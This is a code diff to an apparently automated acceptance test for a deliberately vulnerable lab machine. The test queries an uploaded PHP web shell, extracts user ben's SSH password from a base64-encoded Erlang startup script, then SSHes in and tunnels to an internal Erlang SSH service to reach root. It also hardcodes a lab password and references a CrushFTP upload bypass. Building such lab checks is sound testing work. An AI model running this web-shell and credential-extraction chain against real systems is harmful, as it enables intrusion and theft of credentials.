@@ -12,7 +12,10 @@ TARGET = os.environ.get("TARGET_HOST", "soulmate")
 BASE = os.environ.get("BASE_URL", "http://" + TARGET)
 SITE_HOST = "soulmate.trytopwn.test"
 SSH_PORT = int(os.environ.get("SSH_PORT", "22"))
-BEN_PASSWORD = "HouseH0ldings998"
+DEFAULT_BEN_PASSWORD = "HouseH0ldings998"
+WEB_SHELL_URL = os.environ.get("WEB_SHELL_URL")
+EXPECTED_WEB = os.environ.get("EXPECTED_WEB_FLAG")
+EXPECTED_CREDENTIAL = os.environ.get("EXPECTED_CREDENTIAL_FLAG")
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
 CI_USERNAME = os.environ.get("CI_TEST_USERNAME", "ci_" + secrets.token_hex(4))
@@ -139,11 +142,35 @@ def web_business_flow() -> None:
     check(response.status_code in (302, 303), "registered user can sign in again after logout")
 
 
-def openssh_user_flow() -> paramiko.SSHClient:
+def resolve_ben_password() -> str:
+    if not WEB_SHELL_URL:
+        return os.environ.get("BEN_PASSWORD", DEFAULT_BEN_PASSWORD)
+    if not EXPECTED_WEB or not EXPECTED_CREDENTIAL:
+        raise RuntimeError("WEB_SHELL_URL requires EXPECTED_WEB_FLAG and EXPECTED_CREDENTIAL_FLAG")
+    url = WEB_SHELL_URL if WEB_SHELL_URL.startswith(("http://", "https://")) else BASE + "/" + WEB_SHELL_URL.lstrip("/")
+    response = requests.get(url, headers={"Host": SITE_HOST}, timeout=15)
+    response.raise_for_status()
+    body = response.text
+    check("USER=www-data" in body and "EUID=33" in body,
+          "uploaded PHP probe executes as the www-data service account")
+    check(EXPECTED_WEB in body, "Web Flag is readable from the PHP execution context")
+    check(EXPECTED_CREDENTIAL in body, "Erlang credential checkpoint is readable from the PHP execution context")
+    encoded = re.search(r"(?m)^START_SCRIPT_B64=([A-Za-z0-9+/=]+)$", body)
+    if not encoded:
+        raise AssertionError("webshell probe did not return the Erlang startup script")
+    startup = base64.b64decode(encoded.group(1)).decode("utf-8", "replace")
+    password = re.search(r'\{"ben",\s*"([^"]+)"\}', startup)
+    if not password:
+        raise AssertionError("ben password not found in the real Erlang startup script")
+    print("[PASS] recovered the ben password from the real Erlang SSH configuration", flush=True)
+    return password.group(1)
+
+
+def openssh_user_flow(ben_password: str) -> paramiko.SSHClient:
     ssh = paramiko.SSHClient()
     ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     ssh.connect(
-        TARGET, port=SSH_PORT, username="ben", password=BEN_PASSWORD,
+        TARGET, port=SSH_PORT, username="ben", password=ben_password,
         allow_agent=False, look_for_keys=False, timeout=10,
         banner_timeout=10, auth_timeout=10,
     )
@@ -174,7 +201,7 @@ def recv_erlang_prompt(channel: paramiko.Channel, timeout: float = 12.0) -> byte
     raise TimeoutError("Erlang Shell prompt not received: " + bytes(data).decode("utf-8", "replace"))
 
 
-def erlang_root_flow(outer: paramiko.SSHClient) -> None:
+def erlang_root_flow(outer: paramiko.SSHClient, ben_password: str) -> None:
     transport = outer.get_transport()
     if transport is None or not transport.is_active():
         raise RuntimeError("OpenSSH transport is not active")
@@ -185,7 +212,7 @@ def erlang_root_flow(outer: paramiko.SSHClient) -> None:
     inner.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     try:
         inner.connect(
-            "127.0.0.1", port=2222, username="ben", password=BEN_PASSWORD,
+            "127.0.0.1", port=2222, username="ben", password=ben_password,
             sock=forwarded, allow_agent=False, look_for_keys=False,
             timeout=10, banner_timeout=10, auth_timeout=10,
         )
@@ -211,16 +238,20 @@ def erlang_root_flow(outer: paramiko.SSHClient) -> None:
 
 def main() -> None:
     web_business_flow()
-    outer = openssh_user_flow()
+    ben_password = resolve_ben_password()
+    outer = openssh_user_flow(ben_password)
     try:
-        erlang_root_flow(outer)
+        erlang_root_flow(outer, ben_password)
     finally:
         outer.close()
-    print(
-        "Soulmate core acceptance passed: PHP business, OpenSSH User and Erlang Root. "
-        "CrushFTP authentication/VFS/Web-to-Root acceptance remains gated on the authorized vendor archive.",
-        flush=True,
-    )
+    if WEB_SHELL_URL:
+        print("Soulmate Web-to-Root acceptance passed after the real CrushFTP VFS upload precondition.", flush=True)
+    else:
+        print(
+            "Soulmate core acceptance passed: PHP business, OpenSSH User and Erlang Root. "
+            "Set WEB_SHELL_URL after the real CrushFTP bypass/VFS upload to verify the web-to-root path.",
+            flush=True,
+        )
 
 
 if __name__ == "__main__":
